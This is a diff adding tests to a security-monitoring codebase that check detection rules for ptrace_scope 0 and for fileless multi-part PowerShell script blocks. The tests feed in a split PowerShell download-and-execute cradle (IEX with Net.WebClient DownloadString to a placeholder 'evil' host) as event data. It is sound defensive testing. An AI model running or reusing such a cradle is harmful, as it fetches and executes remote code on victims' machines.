@@ -243,6 +243,74 @@ async function main(): Promise<void> {
     }
   }
 
+  // ── The two NEW signals that do not already promote ──────────────────────
+  //
+  // The endpoint agent's injection/fileless/WMI findings ALREADY promote on
+  // their category (rootcheck, persistence) with a technique attached, so a
+  // correlation rule for those would be the duplicate this file exists to stop.
+  // Two of the new signals do NOT promote, and only a rule reaches them:
+  //
+  //   • ptrace_scope 0 — rootcheck ships it at INFO with no technique, so
+  //     classifyAgentDetection declines it (gate 2), even though "rootcheck"
+  //     is a promoted category. The fate is COMPUTED here, not assumed.
+  //   • a fileless PowerShell script block — winlog stamps "endpoint", which
+  //     is neither promoted nor telemetry, so it is RULE-ONLY.
+  {
+    const { classifyAgentDetection } = await import("../server/agentDetectionAlerts");
+    const winlog = (await import("module")).createRequire(import.meta.url)("../agent/exsiem-winlog.js");
+
+    // 1) Yama ptrace_scope, from the agent's real wording (read from source).
+    const scopeRule = byName.get("Linux Yama ptrace Restrictions Disabled");
+    ok(!!scopeRule, `"Linux Yama ptrace Restrictions Disabled" ships in the library`);
+    ok(scopeRule?.isEnabled !== false, "…ENABLED");
+    const scopeMsg = tmpl.find((t) => t.module === "exsiem-rootcheck" && /ptrace_scope is 0/.test(t.text));
+    ok(!!scopeMsg, "agent/exsiem-rootcheck.js still emits the ptrace_scope-0 finding this rule was written for");
+    if (scopeRule && scopeMsg) {
+      ok(matches(scopeRule, scopeMsg.text, compile) === true, `the rule fires on what the agent really emits: ${scopeMsg.text.slice(0, 70)}`);
+      ok(matches(scopeRule, "Rootcheck: kernel.yama.ptrace_scope is 1 — restricted; only a parent may attach", compile) === false,
+        "…and NOT on the healthy posture (scope 1), the near miss that would make it noise");
+    }
+    // Fate: info + no technique → not promoted, so the rule is the only route.
+    const scopePromote = classifyAgentDetection(
+      { category: "rootcheck", level: "info", source: "rootcheck",
+        message: "Rootcheck: kernel.yama.ptrace_scope is 0 — any process may ptrace any other of the same user; set it to 1",
+        metadata: { check: "ptrace-scope", value: 0 } } as any, "agent-1", "t1");
+    ok(scopePromote === null,
+      "the ptrace_scope-0 finding does NOT promote (info, no technique) — so a rule is the only route and this one does not double-alert");
+
+    // 2) A fileless multi-part PowerShell script block, built by the REAL
+    // winlog emitter so the message cannot drift out from under the rule.
+    const sbRule = byName.get("PowerShell In-Memory Script Block Spanning Multiple Parts");
+    ok(!!sbRule, `"PowerShell In-Memory Script Block Spanning Multiple Parts" ships in the library`);
+    ok(sbRule?.isEnabled !== false, "…ENABLED");
+    const CH = "Microsoft-Windows-PowerShell/Operational";
+    const sb4104 = (rid: number, num: number, total: number, text: string, path = "") =>
+      `<Event><System><Provider Name='Microsoft-Windows-PowerShell'/><EventID>4104</EventID><Level>5</Level>` +
+      `<TimeCreated SystemTime='2026-09-18T05:00:0${rid % 10}.000Z'/><EventRecordID>${rid}</EventRecordID>` +
+      `<Channel>${CH}</Channel><Computer>WIN-01</Computer></System><EventData>` +
+      `<Data Name='MessageNumber'>${num}</Data><Data Name='MessageTotal'>${total}</Data>` +
+      `<Data Name='ScriptBlockText'>${text}</Data><Data Name='ScriptBlockId'>SB1</Data>` +
+      `<Data Name='Path'>${path}</Data></EventData></Event>`;
+    const recs = winlog.parseEvents(sb4104(1, 1, 2, "IEX(New-Object Net.WebClient)") + sb4104(2, 2, 2, ".DownloadString('http://evil')"), CH);
+    const plan = winlog.reassembleScriptBlocks(recs);
+    const merged = plan.get(1).merged;
+    const sbEvent = winlog.scriptBlockEvent(merged, winlog.scriptBlockOf(merged), "info");
+    if (sbRule) {
+      ok(matches(sbRule, sbEvent.message, compile) === true, `the rule fires on the reassembled in-memory block: ${sbEvent.message.slice(0, 74)}`);
+      // Near miss 1: a single-part interactive command (part 1/1) — must not fire.
+      const one = winlog.parseEvents(sb4104(9, 1, 1, "Get-Process"), CH);
+      const oneEvent = winlog.scriptBlockEvent(one[0], winlog.scriptBlockOf(one[0]), "info");
+      ok(matches(sbRule, oneEvent.message, compile) === false, "…and NOT on a single-part interactive command (an analyst would mute it otherwise)");
+      // Near miss 2: a large block that came FROM A FILE — a module import, not fileless.
+      const fromFile = winlog.parseEvents(sb4104(10, 1, 2, "part-a", "C:\\ops\\m.psm1") + sb4104(11, 2, 2, "part-b", "C:\\ops\\m.psm1"), CH);
+      const fileEvent = winlog.scriptBlockEvent(fromFile[0], winlog.scriptBlockOf(winlog.reassembleScriptBlocks(fromFile).get(10).merged), "info");
+      ok(matches(sbRule, fileEvent.message, compile) === false, "…nor on a large block backed by a script FILE (a module import, not fileless execution)");
+    }
+    // Fate: "endpoint" is neither promoted nor telemetry → rule-only.
+    ok(classifyAgentDetection({ category: "endpoint", level: "info", source: "windows-eventlog", message: sbEvent.message, metadata: {} } as any, "agent-1", "t1") === null,
+      "a windows-eventlog script-block event does NOT promote — the rule is its only route to an alert");
+  }
+
   // ── The audit tool must AGREE ────────────────────────────────────────────
   // The cases above check the rules in isolation. This checks the claim the
   // commit actually makes: that these specific agent messages are no longer
